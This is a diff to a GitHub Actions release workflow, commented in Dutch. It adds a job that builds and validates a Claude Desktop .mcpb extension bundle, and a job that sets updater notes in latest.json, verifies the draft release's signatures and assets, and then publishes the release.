+  # De Claude Desktop-bundel (`.mcpb`): met de app via de bridge, zonder app via de ingebouwde headless
+  # server (#730); zonder signing.
+  # Bouwt met `npm run build:mcpb`, controleert het manifest met de officiële CLI (vaste versie,
+  # dezelfde als mcpb.yml) en zet het bestand als asset op de draft. Zie docs/mcp-verificatie.md.
+  build-mcpb:
+    needs: create-release
+    timeout-minutes: 15
+    permissions:
+      contents: write
+    runs-on: ubuntu-latest
+
+    steps:
+      - uses: actions/checkout@v5
+
+      - name: Setup Node.js
+        uses: actions/setup-node@v5
+        with:
+          node-version: 22
+          cache: npm
+
+      - name: Install dependencies (npm ci)
+        run: npm ci
+
+      - name: Build and upload the Claude Desktop extension (.mcpb)
+        env:
+          GH_TOKEN: ${{ secrets.GITHUB_TOKEN }}
+          VERSION: ${{ needs.create-release.outputs.version }}
+          REPO: ${{ github.repository }}
+          MCPB_CLI: '@anthropic-ai/mcpb@2.1.2'
+          npm_config_ignore_scripts: 'true'
+        run: |
+          set -euo pipefail
+          node scripts/build-mcpb.mjs --out "$RUNNER_TEMP/mcpb"
+          npx --yes "$MCPB_CLI" validate "$RUNNER_TEMP/mcpb/bundle/manifest.json"
+          ASSET="$RUNNER_TEMP/mcpb/open-planner-studio-${VERSION#v}.mcpb"
+          test -f "$ASSET"
+          gh release upload "$VERSION" "$ASSET" --clobber --repo "$REPO"
+
+  publish-release:
+    timeout-minutes: 20
+    permissions:
+      contents: write
+    runs-on: ubuntu-latest
+    needs: [create-release, build-linux-mac, build-windows, build-mcpb]
+
+    steps:
+      - uses: actions/checkout@v5
+
+      # Node 22 zoals de rest van de workflow; verify-release.mjs en
+      # release-notes.mjs draaien hier.
+      - name: Setup Node.js
+        uses: actions/setup-node@v5
+        with:
+          node-version: 22
+
+      # Het `notes`-veld in latest.json is wat de updater-dialoog toont op het
+      # moment dat de update wordt aangeboden. tauri-action laat het leeg, dus
+      # zetten we het hier — als laatste stap vóór publicatie, zodat het niet
+      # botst met de Windows-re-sign-stap die latest.json óók herschrijft.
+      - name: Set updater notes in latest.json
+        # Blokkerend: `gh release upload --clobber` verwijdert de oude
+        # latest.json vóór de upload. Faalt de upload, dan heeft de release geen
+        # manifest meer en vindt geen enkele installatie de update. Dan moet de
+        # release een draft blijven (review release v2026.10.0, bevinding 1).
+        env:
+          GH_TOKEN: ${{ secrets.GITHUB_TOKEN }}
+          VERSION: ${{ needs.create-release.outputs.version }}
+          REPO: ${{ github.repository }}
+        run: |
+          set -euo pipefail
+          node scripts/release-notes.mjs "$VERSION" --format=notes > release-notes.txt
+          gh release download "$VERSION" --pattern "latest.json" --output latest.json --clobber --repo "$REPO"
+          # ${...} en backticks zijn JavaScript; de shell mag ze niet uitbreiden.
+          # shellcheck disable=SC2016
+          node -e '
+            const fs = require("node:fs");
+            const latest = JSON.parse(fs.readFileSync("latest.json", "utf8"));
+            latest.notes = fs.readFileSync("release-notes.txt", "utf8");
+            fs.writeFileSync("latest.json", JSON.stringify(latest, null, 2));
+            console.log(`notes: ${latest.notes.length} tekens, ${Object.keys(latest.platforms ?? {}).length} platform-entries`);
+          '
+          gh release upload "$VERSION" latest.json --clobber --repo "$REPO"
+
+      # Laatste poort vóór publicatie: dezelfde controle als release-verify.yml,
+      # maar op de draft. Elke platform-URL in latest.json wijst naar een asset
+      # van deze release, elke signature is gelijk aan die .sig en verifieert
+      # tegen de updater-pubkey, en alle tien platformsleutels zijn er. Bij een
+      # FOUT blijft de release een draft. Zie docs/release-verificatie.md.
+      - name: Controleer de draft vóór publicatie (verify-release.mjs --draft-id)
+        env:
+          GH_TOKEN: ${{ secrets.GITHUB_TOKEN }}
+          VERSION: ${{ needs.create-release.outputs.version }}
+          RELEASE_ID: ${{ needs.create-release.outputs.release_id }}
+          REPO: ${{ github.repository }}
+        run: |
+          set -euo pipefail
+          mkdir -p "$RUNNER_TEMP/assets"
+          status=0
+          node scripts/verify-release.mjs "$VERSION" --repo "$REPO" --draft-id "$RELEASE_ID" \
+            --dir "$RUNNER_TEMP/assets" --out "$RUNNER_TEMP/verify-release.md" > /dev/null || status=$?
+          if [ -f "$RUNNER_TEMP/verify-release.md" ]; then cat "$RUNNER_TEMP/verify-release.md" >> "$GITHUB_STEP_SUMMARY"; fi
+          if [ "$status" -ne 0 ]; then
+            echo "::error::verify-release.mjs gaf exit $status; de release blijft een draft"
+            exit 1
+          fi
+
+      - name: Publish release
+        id: publish-release
+        uses: actions/github-script@v8
+        env:
+          release_id: ${{ needs.create-release.outputs.release_id }}
+        with:
+          script: |
+            await github.rest.repos.updateRelease({
+              owner: context.repo.owner,
+              repo: context.repo.repo,
+              release_id: process.env.release_id,
+              draft: false,
+              prerelease: false
+            });
